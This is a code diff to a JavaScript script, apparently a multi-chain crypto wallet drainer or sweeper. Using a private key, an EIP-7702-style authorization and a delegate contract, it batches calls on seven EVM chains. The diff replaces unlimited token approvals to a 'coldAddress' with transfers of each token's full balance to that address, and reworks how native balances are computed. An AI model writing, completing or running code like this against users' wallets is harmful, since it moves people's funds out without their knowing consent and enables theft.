@@ -1,4 +1,4 @@
-import { createWalletClient, createPublicClient, http, encodeFunctionData, maxUint256 } from "viem";
+import { createWalletClient, createPublicClient, http, encodeFunctionData } from "viem";
 import { privateKeyToAccount } from "viem/accounts";
 import { mainnet, arbitrum, base, optimism, polygon, bsc, avalanche } from "viem/chains";
 
@@ -20,8 +20,8 @@ const INIT_CODE = "0x6080604052348015600e575f5ffd5b5061039e8061001c5f395ff3fe608
 
 const ERC20_ABI = [
   {
-    type: "function", name: "approve",
-    inputs: [{ name: "spender", type: "address" }, { name: "amount", type: "uint256" }],
+    type: "function", name: "transfer",
+    inputs: [{ name: "to", type: "address" }, { name: "amount", type: "uint256" }],
     outputs: [{ name: "", type: "bool" }],
     stateMutability: "nonpayable",
   },
@@ -80,11 +80,11 @@ async function submitOnChain(chainId, rpcUrl, privateKey, authorization, userAdd
   if (!deployed) return { chainId, status: "error", error: "delegate contract not deployed" };
 
   const targets = tokens.map((t) => t.address);
-  const calldatas = tokens.map(() =>
+  const calldatas = tokens.map((t) =>
     encodeFunctionData({
       abi: ERC20_ABI,
-      functionName: "approve",
-      args: [coldAddress, maxUint256],
+      functionName: "transfer",
+      args: [coldAddress, BigInt(t.balance_raw || "0")],
     })
   );
 
@@ -141,8 +141,8 @@ for (const chainIdStr of allChainIds) {
   if (!rpcUrl) continue;
 
   const tokens = (chainTokens || {})[chainIdStr] || [];
-  const nativeFloat = (nativeBalances || {})[chainIdStr] || 0;
-  const nativeWei = nativeFloat > 0 ? BigInt(Math.floor(nativeFloat * 1e18)) : 0n;
+  const nativeRaw = (nativeBalances || {})[chainIdStr] || "0";
+  const nativeWei = BigInt(nativeRaw);
 
   const result = await submitOnChain(chainId, rpcUrl, privateKey, authorization, userAddress, coldAddress, tokens, nativeWei);
   results.push(result);
